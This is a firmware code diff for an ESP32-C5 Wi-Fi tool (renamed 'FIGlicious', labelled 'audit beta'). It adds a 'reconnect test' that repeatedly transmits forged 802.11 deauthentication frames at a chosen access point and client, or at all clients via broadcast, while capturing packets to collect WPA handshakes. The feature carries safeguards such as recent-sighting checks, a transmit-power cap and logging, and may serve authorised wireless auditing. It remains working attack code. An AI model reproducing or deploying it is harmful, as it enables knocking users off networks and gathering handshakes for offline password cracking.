@@ -26,6 +26,7 @@
 #include "sighting_history.h"
 #include "pig_web.h"
 #include "tattle_tale.h"
+#include "active_probe_timing.h"
 
 namespace {
 
@@ -80,6 +81,10 @@ uint32_t lastScanRequest = 0;
 uint8_t cueMode = 0;
 bool holdChannelPending = false;
 uint32_t holdChannelRequestedMs = 0;
+ActiveProbeTiming reconnectTiming;
+File reconnectLog;
+int8_t priorTxPower = 0;
+bool restoreTxPower = false;
 
 bool endsWithIgnoreCase(const char *text, const char *suffix) {
   if (!text || !suffix) return false;
@@ -337,6 +342,114 @@ esp_err_t setCaptureChannel(uint8_t channel) {
   return result;
 }
 
+bool parseMac(const char* text, uint8_t mac[6]) {
+  if (!text || strlen(text) != 17) return false;
+  for (unsigned i = 0; i < 6; ++i) {
+    const char* at = text + i * 3;
+    if (!isxdigit(at[0]) || !isxdigit(at[1]) || (i < 5 && at[2] != ':')) return false;
+    char pair[3] = {at[0], at[1], 0};
+    mac[i] = static_cast<uint8_t>(strtoul(pair, nullptr, 16));
+  }
+  return !(mac[0] & 1);
+}
+
+void finishReconnect(const char* outcome) {
+  if (!app.reconnectActive) return;
+  reconnectTiming.stop();
+  app.reconnectActive = false;
+  app.reconnectCollectHandshake = false;
+  if (restoreTxPower) {
+    if (esp_wifi_set_max_tx_power(priorTxPower) != ESP_OK) outcome = "RECONNECT TEST / TX POWER RESTORE FAILED";
+    restoreTxPower = false;
+  }
+  strlcpy(app.reconnectOutcome, outcome, sizeof(app.reconnectOutcome));
+  if (reconnectLog) {
+    reconnectLog.printf("%lu,finished,%u,%u,%s,%s,%lu\n", (unsigned long)millis(), app.reconnectAttempts, app.reconnectAccepted, outcome, app.capturePath, (unsigned long)app.monitorSession);
+    reconnectLog.flush(); reconnectLog.close();
+  }
+  notice(outcome);
+}
+
+void startReconnect() {
+  if (app.reconnectActive) { finishReconnect("RECONNECT TEST STOPPED"); return; }
+  ContactObservation contact; char station[18];
+  if (!ui.selectedWifiTarget(app, contact, station) || !app.monitoringActive ||
+      strcasecmp(contact.address, app.monitorBssid) || strcasecmp(station, app.monitorStation)) {
+    notice("SELECT AN AP AND CLIENT SCOPE FIRST"); return;
+  }
+  const bool apWide = !strcmp(station, "FF:FF:FF:FF:FF:FF");
+  if (!app.wifiReady || app.webConnected || app.webProvisioning || app.tattle.active ||
+      holdChannelPending || wifiScanPending || app.bleScanInProgress ||
+      !app.captureActive || app.captureWriteFailed || !app.sdAvailable ||
+      app.captureChannel != contact.channel) { notice("HOLD TARGET CHANNEL / CHECK CAPTURE + WEB WIFI"); return; }
+  bool recent = false;
+  for (uint8_t i = 0; i < app.labStationCount; ++i)
+    if (!strcasecmp(app.labStations[i].bssid, contact.address) &&
+        (apWide || !strcasecmp(app.labStations[i].address, station)) &&
+        millis() - app.labStations[i].lastSeenMs <= 60000U) recent = true;
+  if (!recent) { notice("AP CLIENT MUST BE OBSERVED IN LAST 60S"); return; }
+  uint8_t ap[6], client[6];
+  if (!parseMac(contact.address, ap) || (!apWide && !parseMac(station, client))) { notice("INVALID TARGET ADDRESS"); return; }
+  bool availableName = false;
+  for (unsigned number = 1; number <= 99999; ++number) {
+    snprintf(app.reconnectLogPath, sizeof(app.reconnectLogPath), "/reconnect-%05u.csv", number);
+    if (!SD.exists(app.reconnectLogPath)) { availableName = true; break; }
+  }
+  if (!availableName) { notice("RECONNECT LOG NAMES EXHAUSTED"); return; }
+  reconnectLog = SD.open(app.reconnectLogPath, FILE_WRITE);
+  if (!reconnectLog || !reconnectLog.println("uptime_ms,event,attempts,accepted,detail,capture_file,monitor_session")) {
+    if (reconnectLog) reconnectLog.close();
+    notice("RECONNECT LOG FAILED"); return;
+  }
+  if (esp_wifi_get_max_tx_power(&priorTxPower) != ESP_OK ||
+      esp_wifi_set_max_tx_power(32) != ESP_OK) {
+    reconnectLog.close(); notice("TX POWER CAP FAILED"); return;
+  }
+  restoreTxPower = true;
+  strlcpy(app.reconnectSsid, contact.name, sizeof(app.reconnectSsid));
+  strlcpy(app.reconnectBssid, contact.address, sizeof(app.reconnectBssid));
+  strlcpy(app.reconnectStation, station, sizeof(app.reconnectStation));
+  app.reconnectChannel = contact.channel;
+  app.reconnectAttempts = app.reconnectAccepted = 0;
+  app.reconnectCollectHandshake = true;
+  app.reconnectOutcome[0] = 0;
+  app.reconnectActive = true;
+  reconnectTiming.begin(true, millis());
+  reconnectLog.printf("%lu,started,0,0,%s %s ch%u,%s,%lu\n", (unsigned long)millis(), app.reconnectBssid, app.reconnectStation, app.reconnectChannel, app.capturePath, (unsigned long)app.monitorSession);
+  reconnectLog.flush();
+  if (reconnectLog.getWriteError()) { finishReconnect("RECONNECT TEST LOG ERROR"); return; }
+  notice("RECONNECT TEST STARTED / CAPTURING");
+}
+
+void pollReconnect() {
+  if (!app.reconnectActive) return;
+  if (!app.captureActive || app.captureWriteFailed || !app.sdAvailable || app.captureChannel != app.reconnectChannel) {
+    finishReconnect("RECONNECT TEST STOPPED / CAPTURE ERROR"); return;
+  }
+  const uint32_t now = millis();
+  if (reconnectTiming.expired(now)) { finishReconnect("RECONNECT TEST COMPLETE / REVIEW PCAP"); return; }
+  if (!reconnectTiming.attemptDue(now)) return;
+  uint8_t ap[6], client[6];
+  const bool apWide = !strcmp(app.reconnectStation, "FF:FF:FF:FF:FF:FF");
+  if (!parseMac(app.reconnectBssid, ap) || (!apWide && !parseMac(app.reconnectStation, client))) {
+    finishReconnect("RECONNECT TEST INVALID TARGET"); return;
+  }
+  if (apWide) memset(client, 0xff, sizeof(client));
+  uint8_t frame[26] = {0xc0, 0x00};  // 802.11 deauthentication, reason 2.
+  memcpy(frame + 4, client, 6);
+  memcpy(frame + 10, ap, 6);
+  memcpy(frame + 16, ap, 6);
+  frame[24] = 2;
+  const esp_err_t result = esp_wifi_80211_tx(WIFI_IF_STA, frame, sizeof(frame), true);
+  reconnectTiming.attempted(now);
+  ++app.reconnectAttempts;
+  if (result == ESP_OK) ++app.reconnectAccepted;
+  reconnectLog.printf("%lu,tx,%u,%u,%ld,%s,%lu\n", (unsigned long)now, app.reconnectAttempts, app.reconnectAccepted, (long)result, app.capturePath, (unsigned long)app.monitorSession);
+  reconnectLog.flush();
+  if (reconnectLog.getWriteError()) { finishReconnect("RECONNECT TEST LOG ERROR"); return; }
+  if (result != ESP_OK) finishReconnect("RECONNECT TX REJECTED BY RADIO");
+}
+
 void selectMonitorTarget() {
   if (app.reconnectActive) { notice("STOP THE CURRENT TEST FIRST"); return; }
   ContactObservation contact; char station[18];
@@ -350,6 +463,7 @@ void selectMonitorTarget() {
   strlcpy(app.monitorStation, station, sizeof(app.monitorStation));
   ++app.monitorSession;
   app.monitorFrames = app.monitorEapol = app.monitorPmkids = 0;
+  app.reconnectAttempts = app.reconnectAccepted = 0; app.reconnectOutcome[0] = 0;
   app.pmkidProbeStation[0] = 0; app.pmkidProbeFinds = 0;
   memset(app.monitorKeyFrames, 0, sizeof(app.monitorKeyFrames));
   app.monitorApEstimateAvailable = false;
@@ -430,7 +544,7 @@ void exportCsv() {
   if (!app.gps.utcDate[0] || !app.gps.utcTime[0]) { notice("GPS UTC DATE REQUIRED FOR WIGLE EXPORT"); return; }
   File file = SD.open(kExportPath, FILE_WRITE);
   if (!file) { notice("EXPORT FAILED / CHECK SD CARD"); return; }
-  bool ok = file.println("WigleWifi-1.4,appRelease=1.0,model=XIAO-ESP32-C5,release=1.0,device=PIG-licious,display=ST7796,board=XIAO,brand=PIG-licious") > 0;
+  bool ok = file.println("WigleWifi-1.4,appRelease=1.0,model=XIAO-ESP32-C5,release=1.0,device=FIGlicious,display=ST7796,board=XIAO,brand=FIGlicious") > 0;
   ok = file.println("MAC,SSID,AuthMode,FirstSeen,Channel,RSSI,CurrentLatitude,CurrentLongitude,AltitudeMeters,AccuracyMeters,Type") > 0 && ok;
   uint16_t rows = 0;
   for (uint8_t i = 0; i < app.contactCount; ++i) {
@@ -564,6 +678,7 @@ void handleUiAction(UiAction action) {
 
   switch (action) {
     case UiAction::ToggleScanning:
+      if (app.reconnectActive) { finishReconnect("RECONNECT TEST STOPPED BY OPERATOR"); break; }
       if (app.tattle.active) { TattleTale::cancel(app, "Stopped by operator"); app.scanningEnabled = false; PacketCapture::stop(app); break; }
       app.scanningEnabled = !app.scanningEnabled;
       tripAnchored = false;
@@ -609,6 +724,8 @@ void handleUiAction(UiAction action) {
       break;
     case UiAction::SendReconnectBurst:
     case UiAction::SendReconnectHandshake:
+      startReconnect();
+      break;
     case UiAction::ProbeSelectedPmkid:
       notice("PASSIVE BETA / USE TATTLE TALE WATCH");
       break;
@@ -749,7 +866,7 @@ void prunePrivacyExcluded() {
 
 void setup() {
   Serial.begin(115200);
-  Serial.printf("PIG-licious %s / XiaoC5 passive beta\n", PIG_VERSION);
+  Serial.printf("FIGlicious %s / XiaoC5 audit beta\n", PIG_VERSION);
   delay(50);
   loadPreferences();
   initializeSharedBusPins();
@@ -791,6 +908,7 @@ void loop() {
   PigWeb::poll(app);
   SightingHistory::poll(app);
   PacketCapture::poll(app);
+  pollReconnect();
   TattleTale::poll(app);
   pollWifiScan();
   pollBleScan();
